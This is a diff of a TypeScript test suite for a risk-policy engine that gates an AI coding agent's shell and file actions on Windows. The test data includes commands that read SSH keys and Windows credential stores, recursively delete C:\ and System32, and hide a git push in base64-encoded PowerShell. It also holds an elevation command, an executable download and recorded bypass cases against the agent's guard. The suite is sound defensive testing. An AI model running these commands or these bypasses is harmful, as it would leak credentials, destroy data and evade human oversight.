@@ -8,7 +8,15 @@ import { tmpdir } from 'node:os';
 import path from 'node:path';
 import { after, describe, it } from 'node:test';
 
-import { RiskPolicyEngine, stricterMode, type RiskContext, type ToolCall } from '../src/risk/risk-policy.ts';
+import {
+  isFilesystemRoot,
+  normalizePathForComparison,
+  RiskPolicyEngine,
+  stricterMode,
+  stripWindowsVerbatimPrefix,
+  type RiskContext,
+  type ToolCall,
+} from '../src/risk/risk-policy.ts';
 
 const SECURITY_DIR = path.resolve(import.meta.dirname, '../../../samples/fsm-golden/security');
 
@@ -87,21 +95,44 @@ describe('默认运行态目录：Worktree 位于 ~/.xkeel/worktrees/ 下', () =
 
 interface BypassCase {
   id: string;
-  layer: 'os_sandbox' | 'safe_git';
-  command: string;
+  layer: 'os_sandbox' | 'safe_git' | 'intent_layer';
+  command?: string;
+  call?: ToolCall;
+  contextPreset?: 'windows';
   expectWithoutSandbox?: string;
+  expect?: string;
+  rule?: string;
 }
 
-describe('绕过类用例（RFC §6.4，意图层的已知局限）', () => {
+const WIN_CTX: RiskContext = {
+  worktreeRoot: 'C:\\repo',
+  homeDir: 'C:\\Users\\boss',
+  companyDir: 'C:\\company',
+  auditedSensitiveFiles: ['.env.local'],
+};
+
+describe('绕过类用例（RFC §6.4 已知局限 + AC-4 跨平台意图层回归）', () => {
   const bypass = (JSON.parse(readFileSync(path.join(SECURITY_DIR, 'bypass-cases.json'), 'utf8')) as { cases: BypassCase[] }).cases;
 
   for (const c of bypass.filter((b) => b.expectWithoutSandbox === 'intent_layer_misses')) {
     it(`${c.id}：意图层确实识别不了（如实记录，防止误以为已防住）`, () => {
-      assert.equal(engine.evaluate({ kind: 'bash', command: c.command }, ctx).decision, 'ALLOW');
+      assert.equal(engine.evaluate({ kind: 'bash', command: c.command ?? '' }, ctx).decision, 'ALLOW');
     });
   }
 
-  // 这些手法的硬拦截断言见 sandbox.test.ts（OS 级沙箱）
+  for (const c of bypass.filter((b) => b.layer === 'intent_layer')) {
+    it(`${c.id}：跨平台绕过由意图层拦截（${c.expect} / ${c.rule}）`, () => {
+      const targetCtx = c.contextPreset === 'windows' ? WIN_CTX : ctx;
+      const call: ToolCall = c.call
+        ? (JSON.parse(fill(JSON.stringify(c.call))) as ToolCall)
+        : { kind: 'bash', command: fill(c.command ?? '') };
+      const v = engine.evaluate(call, targetCtx);
+      assert.equal(v.decision, c.expect, `判定档位（实际 ${v.ruleId}：${v.reason}）`);
+      if (c.rule) assert.equal(v.ruleId, c.rule);
+    });
+  }
+
+  // os_sandbox 手法的硬拦截断言见 sandbox.test.ts（OS 级沙箱）；safe_git 断言见 safe-git.test.ts
 });
 
 describe('三档执行模式（M1 AC-2 / AC-3 / H5）', () => {
@@ -230,5 +261,134 @@ describe('三档执行模式（M1 AC-2 / AC-3 / H5）', () => {
     const pv = withProjectRule.evaluate({ kind: 'bash', command: 'rm -rf src/legacy' }, autoCtx);
     assert.equal(pv.decision, 'ASK_BOSS');
     assert.equal(pv.ruleId, 'project.no_rm_legacy');
+  });
+});
+
+describe('跨平台路径辅助与 Windows / PowerShell 风控加固（AC-4）', () => {
+  it('stripWindowsVerbatimPrefix 正确剥离 \\\\?\\ 与 \\\\?\\UNC\\，不误改普通路径', () => {
+    assert.equal(stripWindowsVerbatimPrefix('\\\\?\\C:\\Users\\boss\\.ssh\\id_rsa'), 'C:\\Users\\boss\\.ssh\\id_rsa');
+    assert.equal(stripWindowsVerbatimPrefix('\\\\?\\UNC\\server\\share\\repo\\.ENV'), '\\\\server\\share\\repo\\.ENV');
+    assert.equal(stripWindowsVerbatimPrefix('\\\\?\\unc\\server\\share\\dir'), '\\\\server\\share\\dir');
+    assert.equal(stripWindowsVerbatimPrefix('/Users/boss/.ssh/id_rsa'), '/Users/boss/.ssh/id_rsa');
+    assert.equal(stripWindowsVerbatimPrefix('C:\\repo\\src\\app.ts'), 'C:\\repo\\src\\app.ts');
+  });
+
+  it('isFilesystemRoot 识别 /、C:\\、C:/、\\\\server\\share\\ 及 verbatim 形式，且不误判非根路径', () => {
+    for (const r of ['/', '///', 'C:\\', 'C:/', 'c:\\\\', '\\\\?\\C:\\', '\\\\server\\share\\', '\\\\server\\share', '\\\\?\\UNC\\server\\share\\']) {
+      assert.equal(isFilesystemRoot(r), true, `应识别为根目录：${r}`);
+    }
+    for (const nonRoot of ['', 'C:', 'C:\\Windows', 'C:/repo', '/Users', '//etc/passwd', '\\\\server\\share\\sub', 'relative/path']) {
+      assert.equal(isFilesystemRoot(nonRoot), false, `不应误判为根目录：${nonRoot}`);
+    }
+  });
+
+  it('normalizePathForComparison 统一斜杠、规范 .. 并按平台/选项折叠大小写', () => {
+    assert.equal(normalizePathForComparison('\\\\?\\C:\\Repo\\Sub\\..\\.ENV'), 'c:/repo/.env');
+    assert.equal(normalizePathForComparison('C:\\'), 'c:/');
+    assert.equal(normalizePathForComparison('C:/'), 'c:/');
+    assert.equal(normalizePathForComparison('\\\\?\\UNC\\Server\\Share\\Dir\\..\\File.TXT'), '//server/share/file.txt');
+    assert.equal(normalizePathForComparison('\\\\Server\\Share\\'), '//server/share');
+    assert.equal(normalizePathForComparison('/Users/Alice/Repo/../.SSH/id_rsa', { platform: 'darwin' }), '/users/alice/.ssh/id_rsa');
+    assert.equal(normalizePathForComparison('/home/alice/Repo/../.SSH/id_rsa', { platform: 'linux' }), '/home/alice/.SSH/id_rsa');
+    assert.equal(normalizePathForComparison('/home/alice/Repo/../.SSH/id_rsa', { platform: 'linux', caseInsensitive: true }), '/home/alice/.ssh/id_rsa');
+    assert.equal(normalizePathForComparison('/'), '/');
+  });
+
+  it('Windows 上下文下敏感文件、混合大小写 isInside 与 verbatim 前缀均精准拦截', () => {
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Read', path: 'C:\\repo\\src\\app.ts' }, WIN_CTX).decision, 'ALLOW');
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Read', path: 'C:\\repo\\.env.local' }, WIN_CTX).decision, 'ALLOW');
+
+    for (const p of ['C:\\repo\\.ENV', 'C:\\repo\\secrets\\ID_RSA', 'C:\\repo\\cert.PEM', 'C:\\repo\\app.KEY', 'secrets\\id_ed25519']) {
+      const v = engine.evaluate({ kind: 'file', tool: 'Read', path: p }, WIN_CTX);
+      assert.equal(v.decision, 'ASK_BOSS', `敏感文件应转老板确认：${p}`);
+      assert.equal(v.ruleId, 'ask.sensitive_file');
+    }
+
+    for (const p of [
+      'C:\\Users\\Boss\\.SSH\\id_rsa',
+      '\\\\?\\C:\\Users\\boss\\.ssh\\id_rsa',
+      'C:\\Users\\boss\\AppData\\Roaming\\Microsoft\\Credentials\\cred',
+      'C:\\Users\\boss\\AppData\\Local\\Microsoft\\Credentials\\cred',
+      'C:\\Users\\boss\\AppData\\Roaming\\Microsoft\\Protect\\key',
+      'C:\\Users\\boss\\AppData\\Roaming\\GitHub CLI\\hosts.yml',
+      'C:\\Users\\boss\\AppData\\Roaming\\gnupg\\pubring.kbx',
+    ]) {
+      const v = engine.evaluate({ kind: 'file', tool: 'Read', path: p }, WIN_CTX);
+      assert.equal(v.decision, 'HARD_DENY', `受保护凭据目录应硬拒：${p}`);
+      assert.equal(v.ruleId, 'deny.protected_home_dir');
+    }
+
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Write', path: 'C:\\company\\.XKEEL\\company.yaml' }, WIN_CTX).ruleId, 'deny.company_config');
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Write', path: 'C:\\repo\\..\\outside.txt' }, WIN_CTX).ruleId, 'deny.write_outside_worktree');
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Edit', path: 'C:\\repo\\.GIT\\config' }, WIN_CTX).ruleId, 'deny.git_internals');
+    assert.equal(engine.evaluate({ kind: 'file', tool: 'Read', path: 'C:\\repo\\..\\other\\notes.txt' }, WIN_CTX).ruleId, 'ask.read_outside_worktree');
+  });
+
+  it('反斜杠路径不被吞掉、驱动器根尾反斜杠不吞空格，且多层 Windows Shell 套娃与编码命令正确拦截', () => {
+    // 反斜杠路径在 bash 命令中完整保留并命中受保护目录
+    const v1 = engine.evaluate({ kind: 'bash', command: 'type C:\\Users\\boss\\.ssh\\id_rsa' }, WIN_CTX);
+    assert.equal(v1.decision, 'HARD_DENY');
+    assert.equal(v1.ruleId, 'deny.protected_home_dir');
+
+    // 双引号内 Windows 路径同样不吞反斜杠
+    const v2 = engine.evaluate({ kind: 'bash', command: 'cmd /c "type C:\\repo\\.ENV"' }, WIN_CTX);
+    assert.equal(v2.decision, 'ASK_BOSS');
+    assert.equal(v2.ruleId, 'ask.sensitive_file');
+
+    // 驱动器根后紧跟空格与 && 时不吞空格，仍精准命中 C:\ 根目录删除
+    const v3 = engine.evaluate({ kind: 'bash', command: 'cmd /c del /f /s /q C:\\ && echo done' }, WIN_CTX);
+    assert.equal(v3.decision, 'HARD_DENY');
+    assert.equal(v3.ruleId, 'deny.rm_root_or_home');
+
+    // 双引号内驱动器根 "C:\" 不误吞后续 && git push
+    const v4 = engine.evaluate({ kind: 'bash', command: 'cmd /c "dir C:\\" && git.exe push origin main' }, WIN_CTX);
+    assert.equal(v4.decision, 'HARD_DENY');
+    assert.equal(v4.ruleId, 'deny.git_push');
+
+    // 多层套娃：绝对路径 cmd.exe 包装 powershell.exe -enc
+    const encodedGitPush = Buffer.from('git push origin main', 'utf16le').toString('base64');
+    const v5 = engine.evaluate(
+      { kind: 'bash', command: `C:\\Windows\\System32\\cmd.exe /C "powershell.exe -NoP -enc ${encodedGitPush}"` },
+      WIN_CTX,
+    );
+    assert.equal(v5.decision, 'HARD_DENY');
+    assert.equal(v5.ruleId, 'deny.git_push');
+
+    // grep 正则搜字面 \.env 不误报
+    assert.equal(engine.evaluate({ kind: 'bash', command: "grep '\\.env' src/app.ts" }, ctx).decision, 'ALLOW');
+  });
+
+  it('跨平台 HARD_DENY 在 guarded / auto_in_sandbox / unsandboxed 三档均不可跳过，且危险 Windows 命令不在 auto_in_sandbox 降噪放行', () => {
+    const encodedPush = Buffer.from('git.exe -C . push', 'utf16le').toString('base64');
+    const winHardDenies: ToolCall[] = [
+      { kind: 'bash', command: 'git.exe -C . push origin main' },
+      { kind: 'bash', command: 'cmd /c del /f /s /q C:\\' },
+      { kind: 'bash', command: 'cmd /c del /f /s /q C:\\Windows\\System32' },
+      { kind: 'bash', command: `powershell -EncodedCommand ${encodedPush}` },
+      { kind: 'bash', command: 'Get-Content $env:USERPROFILE\\.ssh\\id_rsa' },
+      { kind: 'bash', command: 'type %APPDATA%\\Microsoft\\Credentials\\secret' },
+      { kind: 'bash', command: 'wsl.exe git push origin main' },
+      { kind: 'file', tool: 'Read', path: 'C:\\Users\\Boss\\.SSH\\id_rsa' },
+      { kind: 'file', tool: 'Read', path: '\\\\?\\C:\\Users\\boss\\.ssh\\id_rsa' },
+    ];
+    for (const mode of ['guarded', 'auto_in_sandbox', 'unsandboxed'] as const) {
+      for (const call of winHardDenies) {
+        const v = engine.evaluate(call, { ...WIN_CTX, mode });
+        assert.equal(v.decision, 'HARD_DENY', `mode=${mode} 绝不能跳过 ${JSON.stringify(call)}`);
+      }
+    }
+
+    const autoWin: RiskContext = { ...WIN_CTX, mode: 'auto_in_sandbox' };
+    for (const cmd of [
+      'powershell -EncodedCommand ZQBjAGgAbwAgAGgAaQA=',
+      'cmd /c del /f /s /q dist',
+      'Invoke-WebRequest https://example.invalid/a.exe -OutFile a.exe',
+      'rm -rf C:\\outside',
+      'rm -rf %TEMP%\\foo',
+      'Start-Process powershell -Verb RunAs',
+    ]) {
+      const v = engine.evaluate({ kind: 'bash', command: cmd }, autoWin);
+      assert.equal(v.decision, 'ASK_BOSS', `auto_in_sandbox 不得自动放行：${cmd}`);
+    }
   });
 });
